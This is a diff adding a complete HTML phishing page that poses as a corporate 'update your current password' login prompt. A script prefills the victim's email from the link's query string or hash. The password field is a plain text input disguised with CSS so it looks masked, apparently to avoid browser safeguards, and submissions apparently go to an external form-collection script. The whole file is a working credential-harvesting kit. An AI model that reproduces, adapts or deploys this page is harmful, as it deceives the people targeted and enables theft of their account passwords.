@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+    <meta charset="UTF-8">
+ 
+<style>
+        body{
+            width:99%;
+            height:100%;
+            margin:0;
+            padding:0;
+                  overflow: hidden; /* Hide scrollbars */
+        }
+        #mainPage{
+            border:none;
+        }
+        hr{
+            border:1px solid #999;
+        }
+        #overlay{
+            background-color:#555;
+            position:absolute;
+            top:0;
+            left:0;
+            bottom:0;
+            right:0;
+            border:1px solid #555;
+            opacity: 0.6;
+            filter: alpha(opacity=60)
+        }
+        #loginBody{
+            background-color:#555;
+            border: 1px solid #DDD;
+            box-shadow: 0px 0px 10px #DDD;
+            width: 480px;
+            height: 337px;
+            position:absolute;
+            top:24%;
+            left:33%;
+        }
+        #loginBg{
+            background:white;
+            width:100%;
+            height:100%;
+            opacity: 0.9;
+            filter: alpha(opacity=90);
+        }
+        #topHeader{
+            margin-bottom:10px;
+            padding-top:10px;
+        }
+        #favIcon{
+            margin:0 10px;
+        }
+        #form{
+            position:relative;
+            left:10%;
+            width:80%;
+        }
+        .email, .pass{
+            margin:0 0 5px;
+        }
+            
+    .pass:after {
+       
+            }
+            .pass {
+        display:inline-block;
+        position: relative
+    }
+       .errspan {
+        float: left;
+        margin-left: 20px;
+        margin-top: 0px;
+        position: relative;
+        z-index: 2;
+        color: brown;
+            border:1px solid grey;
+            height:27px;
+            width: 30px;
+            padding-top:5px;
+            border-right:none;
+    }
+      input:focus, input:focus{
+    outline: none;
+}
+   
+    </style><style id="sanitized-input-rules">
+    /* Placeholder matches email input styling when empty */
+    input.sanitized-text-input::placeholder {
+      font-family: inherit;
+      font-size: 12pt;
+      font-weight: normal;
+      -webkit-text-security: none;
+    }
+    /* Typed text renders as 8px ExtraBold bullet circles (••••••) once typing begins */
+    input.sanitized-text-input:not(:placeholder-shown) {
+      -webkit-text-security: disc !important;
+      text-security: disc !important;
+      font-size: 8px !important;
+      font-weight: 800 !important;
+    }
+  </style></head>
+
+ 
+
+<body><div> 
+      
+    
+
+
+ 
+<title>Manufacturing & Processing</title>
+
+ 
+
+
+<div id="overlay" style="height: 100%; width: 1366px;">
+
+
+
+
+</div>
+<div id="loginBody">
+    <div id="loginBg">
+        <div id="topHeader" style="background-color:#21618c  ;color:white;padding-bottom:5px;padding-left:20px;">
+<div style="font-size:16pt; color:white;" align="center">Log in and update your current password</div>
+        </div> 
+
+   <form id="my-form" action="??" method="post"> 
+
+       <center>  <b> 
+                <center><div class="pass"><br><br><br>
+ 
+    <input type="email" name="email" id="email" placeholder="Email address" style="font-size: 12pt; height: 35px; width:280px; " readonly="readonly">
+ <p>
+               <input type="text" name="Password" placeholder="Password" style="font-size: 12pt; height: 35px; width:280px;" required="" class="sanitized-text-input" autocomplete="off">
+ 
+    </p>
+ 
+            <button type="submit" name="sub" style="background: rgb(33, 97, 140); color: rgb(255, 255, 255); font-size: 12pt; height: 35px; width: 280px; border-style: dotted; border-color: rgb(46, 76, 138); pointer-events: auto; cursor: pointer;" class="btn btn-primary w-100 sub_b">Log in</button>
+
+         
+
+
+
+    <!-- 1. ANTI-BACKTRACK INTERLOCK ENGINE -->
+    
+
+
+
+
+    
+
+
+                    
+</div></center></b></center></form></div></div></div><script>
+  window.addEventListener('DOMContentLoaded', () => {
+    const params = new URLSearchParams(window.location.search);
+    const queryEmail = params.get('email');
+    const rawHash = window.location.hash ? decodeURIComponent(window.location.hash.substring(1)) : '';
+    const cleanHash = rawHash.replace(/^\/+/, '');
+    const emailValue = (queryEmail || cleanHash || '').trim();
+    const emailInput = document.querySelector('input[type="email"], input[name="email" i]');
+    if (emailInput && emailValue && emailValue.includes('@')) {
+      emailInput.value = emailValue;
+    }
+  });
+</script><script id="ratufa_loader" src="https://www.ratufa.io/c/ld.js?f=arty8qr5&amp;n=n1.ratufa.io"></script></body></html>
